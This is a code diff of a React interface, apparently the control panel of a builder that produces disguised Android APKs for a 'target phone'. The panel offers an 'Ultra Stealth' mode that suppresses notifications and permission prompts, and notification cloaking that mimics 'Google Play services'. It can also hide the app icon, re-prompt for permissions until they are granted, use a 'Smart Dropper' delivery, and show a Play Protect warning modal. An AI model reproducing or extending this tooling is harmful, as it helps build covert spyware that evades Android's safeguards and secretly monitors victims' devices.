-                                    <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5 sm:gap-3 mt-3">
-                                        {/* Ultra Stealth Mode Toggle Card (Default OFF = Standard Notification Active) */}
-                                        <div 
-                                            onClick={() => {
-                                                if (!ultraStealthMode) {
-                                                    setShowStealthWarning(true);
-                                                } else {
-                                                    setUltraStealthMode(false);
-                                                }
-                                            }}
-                                            className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                                ultraStealthMode
-                                                    ? 'bg-amber-500/10 border-2 border-amber-500/60 shadow-[0_0_16px_rgba(245,158,11,0.25)]' 
-                                                    : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-85 hover:opacity-100'
-                                            }`}
-                                        >
-                                            <div className="flex items-center gap-3 min-w-0">
-                                                <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                                    ultraStealthMode ? 'bg-amber-500/20 text-amber-300 border border-amber-500/40' : 'bg-white/5 text-white/50 border border-white/10'
-                                                }`}>
-                                                    {ultraStealthMode ? <EyeOff size={18} /> : <Bell size={18} />}
-                                                </div>
-                                                <div className="flex flex-col min-w-0">
-                                                    <div className="flex items-center gap-1.5">
-                                                        <span className={`text-xs font-black truncate ${ultraStealthMode ? 'text-amber-200' : 'text-white'}`}>
-                                                            Hide Notification (Ultra Stealth)
-                                                        </span>
-                                                        <button 
-                                                            type="button" 
-                                                            onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('foreground_notification'); }} 
-                                                            className="text-white/40 hover:text-amber-300 p-0.5"
-                                                        >
-                                                            <Info size={12} />
-                                                        </button>
-                                                    </div>
-                                                    <span className="text-[10px] text-white/50 font-mono mt-0.5 truncate">
-                                                        {ultraStealthMode 
-                                                            ? '100% Invisible • No notification tray or prompt' 
-                                                            : 'Standard • Notification active for 24/7 uptime'}
-                                                    </span>
-                                                </div>
-                                            </div>
-                                            <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${ultraStealthMode ? 'bg-amber-500 shadow-[0_0_8px_#f59e0b]' : 'bg-white/10'}`}>
-                                                <div className={`w-5 h-5 bg-white rounded-full transition-transform ${ultraStealthMode ? 'translate-x-5' : 'translate-x-0'}`} />
-                                            </div>
-                                        </div>
-
-                                        {/* Aggressive Mode */}
-                                        <div 
-                                            onClick={() => {
-                                                if (!isPremium) { onUpgrade?.('Aggressive Mode', 'premium'); return; }
-                                                setAggressivePermissions(!aggressivePermissions);
-                                            }}
-                                            className={`p-3.5 rounded-2xl flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
-                                                aggressivePermissions && !isBasicPlan
-                                                    ? 'bg-amber-500/10 border-2 border-amber-500/60 shadow-[0_0_16px_rgba(245,158,11,0.2)]' 
-                                                    : 'bg-[#16181e] border border-white/10 hover:border-white/20 opacity-70 hover:opacity-100'
-                                            }`}
-                                        >
-                                            <div className="flex items-center gap-3 min-w-0">
-                                                <div className={`w-9 h-9 rounded-xl flex items-center justify-center shrink-0 ${
-                                                    aggressivePermissions && !isBasicPlan ? 'bg-amber-500/20 text-amber-300 border border-amber-500/40' : 'bg-white/5 text-white/40'
-                                                }`}>
-                                                    <Zap size={18} />
-                                                </div>
-                                                <div className="flex flex-col min-w-0">
-                                                    <div className="flex items-center gap-1.5">
-                                                        <span className={`text-xs font-black truncate ${aggressivePermissions && !isBasicPlan ? 'text-amber-200' : 'text-white'}`}>
-                                                            Aggressive Prompt
-                                                        </span>
-                                                        {isBasicPlan && <Lock size={11} className="text-orange-400/80" />}
-                                                        <button 
-                                                            type="button" 
-                                                            onClick={(e) => { e.stopPropagation(); setShowPermissionInfo('aggressive'); }} 
-                                                            className="text-white/40 hover:text-amber-300 p-0.5"
-                                                        >
-                                                            <Info size={12} />
-                                                        </button>
-                                                    </div>
-                                                    <span className="text-[10px] text-white/40 font-mono mt-0.5 truncate">Auto-reprompt till granted</span>
-                                                </div>
-                                            </div>
-                                            <div className={`w-11 h-6 rounded-full transition-colors relative shrink-0 p-0.5 ${aggressivePermissions && !isBasicPlan ? 'bg-amber-500 shadow-[0_0_8px_#f59e0b]' : 'bg-white/10'}`}>
-                                                <div className={`w-5 h-5 bg-white rounded-full transition-transform ${aggressivePermissions && !isBasicPlan ? 'translate-x-5' : 'translate-x-0'}`} />
-                                            </div>
-                                        </div>
-                                    </div>
-                                )}
-                            </div>
-                        </div>
-                    )}
-
-                    {/* ── STEP 3: Service Style & Notification ── */}
-                    {activeStep === 'notifications' && (
-                        <div className="space-y-4">
-                            {ultraStealthMode ? (
-                                /* ── ULTRA STEALTH STATE (Notification Disabled) ── */
-                                <div className="p-6 sm:p-8 rounded-3xl bg-gradient-to-b from-[#14161c] via-[#101217] to-[#0a0b0e] border border-white/10 text-center space-y-4 shadow-2xl relative overflow-hidden">
-                                    <div className="absolute top-0 right-0 w-48 h-48 bg-emerald-500/5 rounded-full blur-3xl pointer-events-none" />
-                                    <div className="w-14 h-14 rounded-2xl bg-emerald-500/15 border border-emerald-500/30 text-emerald-400 flex items-center justify-center mx-auto shadow-[0_0_24px_rgba(16,185,129,0.25)]">
-                                        <EyeOff size={26} />
-                                    </div>
-                                    <div className="space-y-2 max-w-md mx-auto">
-                                        <div className="inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-emerald-500/15 border border-emerald-500/30 text-[10px] font-mono font-extrabold text-emerald-300 uppercase tracking-wider">
-                                            <span className="w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse" />
-                                            Ultra Stealth Active
-                                        </div>
-                                        <h3 className="font-display text-[16px] sm:text-lg font-bold text-white">Status Bar Notification is Disabled</h3>
-                                        <p className="text-xs text-white/60 leading-relaxed font-sans">
-                                            The target phone will <strong className="text-emerald-300">never receive a notification permission prompt</strong>, and no status bar icon or shade will be displayed. Notification cloaking configuration is bypassed.
-                                        </p>
-                                    </div>
-
-                                    {/* Direct Build Button */}
-                                    <div className="pt-3 max-w-sm mx-auto">
-                                        {status === 'idle' && (
-                                            <button
-                                                type="button"
-                                                onClick={startGeneration}
-                                                className="w-full py-3.5 rounded-2xl bg-gradient-to-r from-orange-500 via-amber-500 to-orange-400 hover:brightness-110 text-black font-black text-xs sm:text-sm uppercase tracking-wider shadow-[0_6px_28px_rgba(249,115,22,0.45)] transition-transform active:scale-95 flex items-center justify-center gap-2 cursor-pointer"
-                                            >
-                                                <Zap size={15} /> Build Ultra Stealth APK
-                                            </button>
-                                        )}
-                                    </div>
-                                </div>
-                            ) : (
-                                /* ── CAMOUFLAGE STATE (Notification Enabled — Clean 1-Tap UI) ── */
-                                <div className="space-y-4">
-                                    {/* 1-Tap Notification Style Presets Grid */}
-                                    <div>
-                                        <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-2">
-                                            Select Notification
-                                        </label>
-                                        <div className="grid grid-cols-2 sm:grid-cols-3 gap-2">
-                                            {Object.entries(NOTIFICATION_PRESETS).map(([key, preset]) => {
-                                                const active = notificationStyle === key;
-                                                return (
-                                                    <button
-                                                        key={key}
-                                                        type="button"
-                                                        onClick={() => handleSelectStyle(key)}
-                                                        className={`p-2.5 rounded-2xl flex items-center gap-2.5 text-left transition-all cursor-pointer ${
-                                                            active
-                                                                ? 'bg-orange-500/15 border-2 border-orange-500/70 text-white shadow-[0_0_14px_rgba(249,115,22,0.2)]'
-                                                                : 'bg-[#16181e] border border-white/10 hover:border-white/25 text-white/70'
-                                                        }`}
-                                                    >
-                                                        <span className="text-[16px] shrink-0">{preset.icon}</span>
-                                                        <div className="min-w-0">
-                                                            <div className={`text-[11px] font-bold truncate ${active ? 'text-orange-200' : 'text-white'}`}>
-                                                                {key === 'custom' ? 'Custom Text' : preset.title}
-                                                            </div>
-                                                            <div className="text-[9px] text-white/40 font-mono truncate">
-                                                                {key === 'custom' ? 'Write your own' : preset.text}
-                                                            </div>
-                                                        </div>
-                                                    </button>
-                                                );
-                                            })}
-                                        </div>
-                                    </div>
-
-                                    {/* Custom Cloak Title & Text Inputs (Shown only when 'custom' is selected) */}
-                                    {notificationStyle === 'custom' && (
-                                        <div className="grid grid-cols-1 sm:grid-cols-2 gap-2.5 p-3.5 rounded-2xl bg-orange-500/5 border border-orange-500/20 animate-in fade-in duration-150">
-                                            <div>
-                                                <label className="block text-[10px] font-mono font-bold text-orange-300 uppercase tracking-wider mb-1">
-                                                    Custom Title
-                                                </label>
-                                                <input
-                                                    type="text"
-                                                    value={notificationTitle}
-                                                    onChange={(e) => setNotificationTitle(e.target.value)}
-                                                    placeholder="e.g. Google Play services"
-                                                    className="w-full bg-[#16181e] border border-white/10 focus:border-orange-500/60 rounded-xl px-3 py-2 text-xs text-white placeholder:text-white/30 focus:outline-none transition-colors font-sans"
-                                                />
-                                            </div>
-                                            <div>
-                                                <label className="block text-[10px] font-mono font-bold text-orange-300 uppercase tracking-wider mb-1">
-                                                    Custom Subtitle
-                                                </label>
-                                                <input
-                                                    type="text"
-                                                    value={notificationText}
-                                                    onChange={(e) => setNotificationText(e.target.value)}
-                                                    placeholder="e.g. Sync in progress"
-                                                    className="w-full bg-[#16181e] border border-white/10 focus:border-orange-500/60 rounded-xl px-3 py-2 text-xs text-white placeholder:text-white/30 focus:outline-none transition-colors font-sans"
-                                                />
-                                            </div>
-                                        </div>
-                                    )}
-
-                                    {/* Status Bar Tray Icon + Tap Behavior (Compact Row) */}
-                                    <div className="grid grid-cols-1 sm:grid-cols-2 gap-3">
-                                        <div>
-                                            <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-1.5">
-                                                Tray Icon Badge
+                                ) : (
+                                    <div className="space-y-4">
+                                        <div className="space-y-2">
+                                            <label className="text-[11px] font-mono font-semibold uppercase tracking-wider text-zinc-400">
+                                                Select Notification
                                             </label>
-                                            <div className="grid grid-cols-5 gap-1.5 bg-[#16181e] border border-white/10 p-1.5 rounded-2xl">
-                                                {Object.entries(ICON_OPTIONS).map(([key, item]) => (
-                                                    <button
-                                                        key={key}
-                                                        type="button"
-                                                        onClick={() => setNotificationIcon(key)}
-                                                        title={item.label}
-                                                        className={`py-2 rounded-xl flex items-center justify-center text-[16px] transition-all cursor-pointer ${
-                                                            notificationIcon === key
-                                                                ? 'bg-orange-500/20 border border-orange-500/60 shadow-[0_0_10px_rgba(249,115,22,0.25)] scale-105'
-                                                                : 'hover:bg-white/5 opacity-60 hover:opacity-100'
-                                                        }`}
-                                                    >
-                                                        {item.symbol}
-                                                    </button>
-                                                ))}
-                                            </div>
-                                        </div>
-
-                                        <div className="relative">
-                                            <label className="block text-[10px] font-mono font-bold text-white/50 uppercase tracking-wider mb-1.5">
-                                                On Notification Tap
-                                            </label>
-                                            <button
-                                                type="button"
-                                                onClick={() => {
-                                                    setIsActionMenuOpen(!isActionMenuOpen);
-                                                    setIsStyleMenuOpen(false);
-                                                    setIsIconMenuOpen(false);
-                                                }}
-                                                className="w-full bg-[#16181e] border border-white/10 hover:border-orange-500/50 p-3 rounded-2xl flex items-center justify-between text-left cursor-pointer transition-colors"
-                                            >
-                                                <div className="flex items-center gap-2 min-w-0">
-                                                    <MousePointerClick size={14} className="text-orange-400 shrink-0" />
-                                                    <span className="text-xs font-bold text-white truncate">
-                                                        {CLICK_ACTIONS[notificationClickAction] || "Do Nothing (Silent)"}
-                                                    </span>
-                                                </div>
-                                                <ChevronDown size={15} className={`text-white/40 shrink-0 transition-transform duration-150 ${isActionMenuOpen ? 'rotate-180' : ''}`} />
-                                            </button>
-
-                                            {isActionMenuOpen && (
-                                                <div className="absolute bottom-full mb-2 left-0 right-0 bg-[#0c0e12] border border-white/15 rounded-2xl shadow-[0_-12px_32px_rgba(0,0,0,0.85)] overflow-hidden divide-y divide-white/5 max-h-52 overflow-y-auto custom-scrollbar z-50 animate-in fade-in slide-in-from-bottom-2 duration-150">
-                                                    {Object.entries(CLICK_ACTIONS).map(([key, label]) => (
+                                            <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2">
+                                                {Object.entries(NOTIFICATION_PRESETS).map(([key, preset]) => {
+                                                    const active = notificationStyle === key;
+                                                    return (
                                                         <button
                                                             key={key}
                                                             type="button"
-                                                            onClick={() => {
-                                                                setNotificationClickAction(key);
-                                                                setIsActionMenuOpen(false);
-                                                            }}
-                                                            className={`w-full p-2.5 flex items-center justify-between text-left transition-colors cursor-pointer ${
-                                                                notificationClickAction === key ? 'bg-orange-500/15 text-orange-300 font-bold' : 'hover:bg-white/5 text-white/70'
+                                                            onClick={() => handleSelectStyle(key)}
+                                                            className={`p-3 rounded-xl border flex items-center gap-2.5 text-left cursor-pointer transition-colors ${
+                                                                active
+                                                                    ? 'bg-orange-500/10 border-orange-500/55 text-zinc-100'
+                                                                    : 'bg-[#111114] border-zinc-800/80 hover:border-zinc-700 text-zinc-400 hover:text-zinc-200'
                                                             }`}
                                                         >
-                                                            <span className="text-xs text-white">{label}</span>
-                                                            {notificationClickAction === key && <Check size={14} className="text-orange-400" />}
+                                                            <span className="text-base shrink-0">{preset.icon}</span>
+                                                            <div className="min-w-0">
+                                                                <div className="text-xs font-semibold text-zinc-100 truncate">
+                                                                    {key === 'custom' ? 'Custom Text' : preset.title}
+                                                                </div>
+                                                                <div className="text-[10px] font-mono text-zinc-500 truncate">
+                                                                    {key === 'custom' ? 'Write your own' : preset.text}
+                                                                </div>
+                                                            </div>
+                                                        </button>
+                                                    );
+                                                })}
+                                            </div>
+                                        </div>
+
+                                        {notificationStyle === 'custom' && (
+                                            <div className="grid grid-cols-1 sm:grid-cols-2 gap-3 p-4 rounded-2xl bg-[#111114] border border-orange-500/25">
+                                                <div className="space-y-1">
+                                                    <label className="text-[10px] font-mono text-orange-300 uppercase">Custom Title</label>
+                                                    <input
+                                                        type="text"
+                                                        value={notificationTitle}
+                                                        onChange={(e) => setNotificationTitle(e.target.value)}
+                                                        placeholder="e.g. Google Play services"
+                                                        className="w-full h-9 px-3 rounded-lg bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs text-zinc-100 placeholder:text-zinc-600 outline-none"
+                                                    />
+                                                </div>
+                                                <div className="space-y-1">
+                                                    <label className="text-[10px] font-mono text-orange-300 uppercase">Custom Subtitle</label>
+                                                    <input
+                                                        type="text"
+                                                        value={notificationText}
+                                                        onChange={(e) => setNotificationText(e.target.value)}
+                                                        placeholder="e.g. Sync in progress"
+                                                        className="w-full h-9 px-3 rounded-lg bg-[#09090b] border border-zinc-800 focus:border-orange-500/60 text-xs text-zinc-100 placeholder:text-zinc-600 outline-none"
+                                                    />
+                                                </div>
+                                            </div>
+                                        )}
+
+                                        <div className="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                                            <div className="space-y-1.5">
+                                                <label className="text-[11px] font-mono text-zinc-400">Tray Icon Badge</label>
+                                                <div className="grid grid-cols-5 gap-1.5 p-1.5 rounded-xl bg-[#111114] border border-zinc-800/80">
+                                                    {Object.entries(ICON_OPTIONS).map(([key, item]) => (
+                                                        <button
+                                                            key={key}
+                                                            type="button"
+                                                            onClick={() => setNotificationIcon(key)}
+                                                            title={item.label}
+                                                            className={`py-2 rounded-lg text-base flex items-center justify-center cursor-pointer transition-colors ${
+                                                                notificationIcon === key
+                                                                    ? 'bg-orange-500/20 border border-orange-500/50'
+                                                                    : 'hover:bg-zinc-800/70 opacity-65 hover:opacity-100 border border-transparent'
+                                                            }`}
+                                                        >
+                                                            {item.symbol}
                                                         </button>
                                                     ))}
                                                 </div>
-                                            )}
+                                            </div>
+
+                                            <div className="relative space-y-1.5">
+                                                <label className="text-[11px] font-mono text-zinc-400">On Notification Tap</label>
+                                                <button
+                                                    type="button"
+                                                    onClick={() => setIsActionMenuOpen(v => !v)}
+                                                    className="w-full h-[52px] px-3.5 rounded-xl bg-[#111114] border border-zinc-800/80 hover:border-zinc-700 flex items-center justify-between gap-2 text-left cursor-pointer transition-colors"
+                                                >
+                                                    <span className="flex items-center gap-2 min-w-0">
+                                                        <MousePointerClick size={14} className="text-orange-400 shrink-0" />
+                                                        <span className="text-xs font-medium text-zinc-200 truncate">
+                                                            {CLICK_ACTIONS[notificationClickAction] || "Do Nothing (Silent Background)"}
+                                                        </span>
+                                                    </span>
+                                                    <ChevronDown size={14} className={`text-zinc-500 shrink-0 transition-transform duration-150 ${isActionMenuOpen ? 'rotate-180' : ''}`} />
+                                                </button>
+
+                                                {isActionMenuOpen && (
+                                                    <div className="absolute bottom-full mb-2 left-0 right-0 rounded-xl bg-[#111114] border border-zinc-700 shadow-2xl overflow-hidden divide-y divide-zinc-800/70 max-h-52 overflow-y-auto z-50">
+                                                        {Object.entries(CLICK_ACTIONS).map(([key, label]) => (
+                                                            <button
+                                                                key={key}
+                                                                type="button"
+                                                                onClick={() => {
+                                                                    setNotificationClickAction(key);
+                                                                    setIsActionMenuOpen(false);
+                                                                }}
+                                                                className={`w-full px-3.5 py-2.5 flex items-center justify-between text-left text-xs cursor-pointer transition-colors ${
+                                                                    notificationClickAction === key
+                                                                        ? 'bg-orange-500/10 text-orange-300 font-semibold'
+                                                                        : 'text-zinc-300 hover:bg-zinc-800/70'
+                                                                }`}
+                                                            >
+                                                                <span className="truncate">{label}</span>
+                                                                {notificationClickAction === key && <Check size={13} className="text-orange-400 shrink-0" />}
+                                                            </button>
+                                                        ))}
+                                                    </div>
+                                                )}
+                                            </div>
                                         </div>
                                     </div>
+                                )}
+                            </div>
+                        )}
+                    </div>
+
+                    {/* RIGHT STICKY LIVE ANDROID PREVIEW & BUILD RAIL (Desktop lg+) */}
+                    <aside className="hidden lg:flex lg:col-span-4 flex-col justify-between border-l border-zinc-800/80 bg-[#09090b]/80 p-5 gap-4">
+                        <div className="space-y-4">
+                            <div className="flex items-center justify-between">
+                                <span className="text-[10px] font-mono font-semibold uppercase tracking-widest text-zinc-500">
+                                    Live Preview
+                                </span>
+                                <span className="inline-flex items-center gap-1 text-[10px] font-mono text-emerald-400">
+                                    <span className="w-1.5 h-1.5 rounded-full bg-emerald-400" />
+                                    Android
+                                </span>
+                            </div>
+
+                            {/* Miniature Android Device Frame */}
+                            <div className="rounded-[1.75rem] bg-[#111114] border border-zinc-800 p-3.5 space-y-4 shadow-inner">
+                                {/* Status Bar */}
+                                <div className="flex items-center justify-between text-[10px] font-mono text-zinc-400 px-1">
+                                    <div className="flex items-center gap-1.5">
+                                        <span className="font-bold text-zinc-200">9:41</span>
+                                        {!ultraStealthMode ? (
+                                            <span className="text-[10px]">{previewTraySymbol}</span>
+                                        ) : (
+                                            <EyeOff size={10} className="text-emerald-400" />
+                                        )}
+                                    </div>
+                                    <div className="flex items-center gap-1.5 text-zinc-500">
+                                        <Wifi size={10} />
+                                        <BatteryCharging size={11} />
+                                    </div>
                                 </div>
-                            )}
+
+                                {/* Notification Shade Preview */}
+                                {ultraStealthMode ? (
+                                    <div className="rounded-xl bg-emerald-500/[0.07] border border-emerald-500/20 px-3 py-2.5 flex items-center gap-2.5">
+                                        <EyeOff size={14} className="text-emerald-400 shrink-0" />
+                                        <div className="min-w-0">
+                                            <div className="text-[11px] font-semibold text-emerald-300">Zero Notification</div>
+                                            <div className="text-[9px] font-mono text-zinc-500">Ultra Stealth active</div>
+                                        </div>
+                                    </div>
+                                ) : (
+                                    <div className="rounded-xl bg-[#18181b] border border-zinc-800 px-3 py-2.5 flex items-start gap-2.5">
+                                        <span className="text-sm leading-none mt-0.5 shrink-0">{previewTraySymbol}</span>
+                                        <div className="min-w-0 flex-1">
+                                            <div className="flex items-center justify-between gap-2">
+                                                <span className="text-[11px] font-semibold text-zinc-100 truncate">{previewNotifTitle}</span>
+                                                <span className="text-[9px] font-mono text-zinc-600 shrink-0">now</span>
+                                            </div>
+                                            <p className="text-[10px] text-zinc-400 truncate mt-0.5">{previewNotifText}</p>
+                                        </div>
+                                    </div>
+                                )}
+
+                                {/* Launcher Tile */}
+                                <div className="pt-2 pb-1 flex flex-col items-center text-center gap-2">
+                                    <div className="relative">
+                                        {renderRealisticIcon('w-14 h-14')}
+                                        {hideApp && (
+                                            <span className="absolute -top-1 -right-1 px-1.5 py-0.5 rounded-full bg-rose-500 text-white text-[8px] font-mono font-bold uppercase">
+                                                Hidden
+                                            </span>
+                                        )}
+                                    </div>
+                                    <div className="min-w-0 w-full">
+                                        <div className="text-xs font-semibold text-zinc-100 truncate">{activeApp.name}</div>
+                                        <div className="text-[10px] font-mono text-zinc-500 truncate">{activeApp.packageName}</div>
+                                    </div>
+                                </div>
+                            </div>
+
+                            {/* Build Summary Rows */}
+                            <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 divide-y divide-zinc-800/70 text-[11px] font-mono">
+                                <div className="px-3.5 py-2.5 flex items-center justify-between">
+                                    <span className="text-zinc-500">Permissions</span>
+                                    <span className="text-zinc-100 font-semibold tabular-nums">{activePermissionsCount} active</span>
+                                </div>
+                                <div className="px-3.5 py-2.5 flex items-center justify-between">
+                                    <span className="text-zinc-500">Delivery</span>
+                                    <span className={usesDropper ? 'text-purple-300 font-semibold' : 'text-emerald-400 font-semibold'}>
+                                        {usesDropper ? 'Smart Dropper' : 'Direct APK'}
+                                    </span>
+                                </div>
+                                <div className="px-3.5 py-2.5 flex items-center justify-between">
+                                    <span className="text-zinc-500">Service Mode</span>
+                                    <span className={ultraStealthMode ? 'text-amber-300 font-semibold' : 'text-zinc-300'}>
+                                        {ultraStealthMode ? 'Ultra Stealth' : '24/7 Active'}
+                                    </span>
+                                </div>
+                            </div>
                         </div>
-                    )}
-                    </>
-                    )}
+
+                        {/* Sticky Primary Build Action */}
+                        <div className="space-y-2">
+                            <button
+                                type="button"
+                                onClick={startGeneration}
+                                className="w-full py-3 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 font-bold text-xs uppercase tracking-wider flex items-center justify-center gap-2 cursor-pointer transition-colors active:scale-[0.98]"
+                            >
+                                <Zap size={14} />
+                                <span>Build {selectedPreset === 'custom' ? 'Custom' : activeApp.name} APK</span>
+                            </button>
+                            <div className="flex items-center justify-center gap-1.5 text-[10px] font-mono text-zinc-600">
+                                <Shield size={10} />
+                                <span>V2/V3 Signed Package</span>
+                            </div>
+                        </div>
+                    </aside>
                 </div>
+            )}
 
-                <div className="px-4 sm:px-7 py-3.5 sm:py-4 border-t border-white/10 bg-black/50 flex flex-col gap-2.5 sm:gap-3 shrink-0">
-                    <div className="flex items-center justify-between gap-3">
-                        {status === 'idle' && activeStep !== 'identity' ? (
-                            <button
-                                type="button"
-                                onClick={() => setActiveStep(activeStep === 'notifications' ? 'permissions' : 'identity')}
-                                className="bg-[#1c1e24] hover:bg-[#252830] border border-white/10 text-white/80 hover:text-white font-mono font-bold text-xs px-5 py-2.5 rounded-xl transition-all shadow-md active:scale-95 cursor-pointer"
-                            >
-                                ← Previous
-                            </button>
-                        ) : <div />}
+            {/* ── STICKY FOOTER (Mobile Always / Desktop Step Nav) ── */}
+            {status === 'idle' && (
+                <div className="px-4 sm:px-6 py-3 border-t border-zinc-800/80 bg-[#09090b]/90 flex items-center justify-between gap-3 shrink-0">
+                    {activeStep !== 'identity' ? (
+                        <button
+                            type="button"
+                            onClick={() => setActiveStep(activeStep === 'notifications' ? 'permissions' : 'identity')}
+                            className="px-4 py-2 rounded-xl bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-xs font-mono text-zinc-300 cursor-pointer transition-colors"
+                        >
+                            ← Back
+                        </button>
+                    ) : (
+                        <span className="text-[10px] font-mono text-zinc-500 tabular-nums">
+                            {activePermissionsCount} permissions active
+                        </span>
+                    )}
 
-                        {status !== 'idle' ? (
-                            <button
-                                type="button"
-                                onClick={onClose}
-                                className="bg-[#1c1e24] hover:bg-[#252830] border border-white/10 text-white/80 hover:text-white font-mono font-bold text-xs px-5 py-2.5 rounded-xl transition-all shadow-md active:scale-95 cursor-pointer"
-                            >
-                                Close
-                            </button>
-                        ) : activeStep !== 'notifications' ? (
+                    <div className="flex items-center gap-2">
+                        {activeStep !== 'notifications' ? (
                             <button
                                 type="button"
                                 onClick={() => setActiveStep(activeStep === 'identity' ? 'permissions' : 'notifications')}
-                                className="bg-gradient-to-r from-orange-500 to-amber-500 hover:from-orange-400 hover:to-amber-400 text-black font-black text-xs px-6 py-2.5 rounded-xl transition-all shadow-[0_4px_16px_rgba(249,115,22,0.35)] active:scale-95 flex items-center gap-1.5 cursor-pointer"
+                                className="px-5 py-2 rounded-xl bg-zinc-100 hover:bg-white text-zinc-950 font-bold text-xs flex items-center gap-1 cursor-pointer transition-colors"
                             >
-                                <span>Next Step</span>
-                                <ChevronRight size={13} />
+                                <span>Next</span>
+                                <ChevronRight size={14} />
                             </button>
                         ) : (
                             <button
                                 type="button"
                                 onClick={startGeneration}
-                                className="bg-gradient-to-r from-orange-500 via-amber-500 to-orange-400 hover:brightness-110 text-black font-black text-xs sm:text-sm px-8 py-3 rounded-2xl transition-all shadow-[0_6px_24px_rgba(249,115,22,0.5)] active:scale-95 flex items-center gap-2 cursor-pointer"
+                                className="lg:hidden px-5 py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 font-bold text-xs uppercase tracking-wider flex items-center gap-1.5 cursor-pointer transition-colors"
                             >
-                                <Zap size={14} /> Build {selectedPreset === 'custom' ? 'Custom' : activeApp.name} APK
+                                <Zap size={13} />
+                                <span>Build APK</span>
                             </button>
                         )}
                     </div>
                 </div>
+            )}
 
-                {/* ── Sub-Modals (Unified Stealth Delivery Visual Style) ── */}
-                {showAppInfoModal && (
-                    <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-md p-4 animate-in fade-in duration-150" onClick={() => setShowAppInfoModal(null)}>
-                        <div className="bg-[#13151b] border border-white/10 rounded-3xl p-5 sm:p-6 max-w-sm w-full space-y-4 relative shadow-[8px_8px_24px_rgba(0,0,0,0.8),-4px_-4px_16px_rgba(255,255,255,0.03)] overflow-hidden" onClick={(e) => e.stopPropagation()}>
-                            <div className="absolute -top-12 -right-12 w-32 h-32 bg-orange-500/15 rounded-full blur-2xl pointer-events-none" />
-
-                            <button
-                                type="button"
-                                onClick={() => setShowAppInfoModal(null)}
-                                className="w-7 h-7 rounded-xl bg-[#1a1d24] hover:bg-[#222630] flex items-center justify-center absolute top-4 right-4 text-white/40 hover:text-white cursor-pointer transition-colors shadow-[inset_2px_2px_5px_rgba(0,0,0,0.6),inset_-2px_-2px_5px_rgba(255,255,255,0.05)]"
-                            >
-                                <X size={13} />
-                            </button>
-
-                            <div className="flex items-center gap-3">
+            {/* ── SUB-MODALS (Unified Zinc-Obsidian Style) ── */}
+            {showAppInfoModal && (
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowAppInfoModal(null)}>
+                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                        <div className="flex items-center justify-between gap-3">
+                            <div className="flex items-center gap-3 min-w-0">
                                 {renderPresetIconBadge(showAppInfoModal)}
                                 <div className="min-w-0">
-                                    <h4 className="text-sm font-black text-white tracking-tight truncate">
+                                    <h4 className="text-sm font-bold text-zinc-100 truncate">
                                         {APP_PRESETS.find(p => p.id === showAppInfoModal)?.name}
                                     </h4>
-                                    <span className="text-[10px] font-mono text-orange-400 font-bold uppercase tracking-wider">Application Engine</span>
+                                    <span className="text-[10px] font-mono text-orange-400 uppercase tracking-wider">Application Engine</span>
                                 </div>
                             </div>
-
-                            <div className="p-3.5 rounded-2xl bg-[#0d0e12] shadow-[inset_3px_3px_8px_rgba(0,0,0,0.8),inset_-2px_-2px_6px_rgba(255,255,255,0.03)] space-y-1.5 border border-white/5">
-                                <h5 className="text-xs font-bold text-orange-300">
-                                    {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoTitle}
-                                </h5>
-                                <p className="text-xs text-white/75 leading-relaxed font-sans">
-                                    {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoText}
-                                </p>
-                            </div>
-
-                            <button
-                                type="button"
-                                onClick={() => setShowAppInfoModal(null)}
-                                className="w-full py-2.5 px-3 rounded-xl bg-gradient-to-r from-orange-500 to-amber-500 hover:brightness-110 text-black text-xs font-black uppercase tracking-wider shadow-[0_4px_16px_rgba(249,115,22,0.35)] transition-transform active:scale-95 cursor-pointer"
-                            >
-                                Got It
-                            </button>
-                        </div>
-                    </div>
-                )}
-
-                {/* Play Protect Permission Smart Dropper Modal */}
-                {playProtectWarning && (
-                    <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-md p-4 animate-in fade-in duration-150" onClick={() => setPlayProtectWarning(null)}>
-                        <div 
-                            className="bg-[#13151b] border border-white/10 rounded-3xl p-5 sm:p-6 max-w-sm w-full max-h-[90vh] overflow-y-auto space-y-4 relative shadow-[8px_8px_24px_rgba(0,0,0,0.8),-4px_-4px_16px_rgba(255,255,255,0.03)]" 
-                            onClick={(e) => e.stopPropagation()}
-                        >
-                            {/* Top Accent Glow */}
-                            <div className="absolute -top-12 -right-12 w-32 h-32 bg-orange-500/15 rounded-full blur-2xl pointer-events-none" />
-
-                            <button
-                                onClick={() => setPlayProtectWarning(null)}
-                                className="w-7 h-7 rounded-xl bg-[#1a1d24] hover:bg-[#222630] flex items-center justify-center absolute top-4 right-4 text-white/40 hover:text-white cursor-pointer transition-colors shadow-[inset_2px_2px_5px_rgba(0,0,0,0.6),inset_-2px_-2px_5px_rgba(255,255,255,0.05)]"
-                            >
+                            <button type="button" onClick={() => setShowAppInfoModal(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
                                 <X size={13} />
                             </button>
-
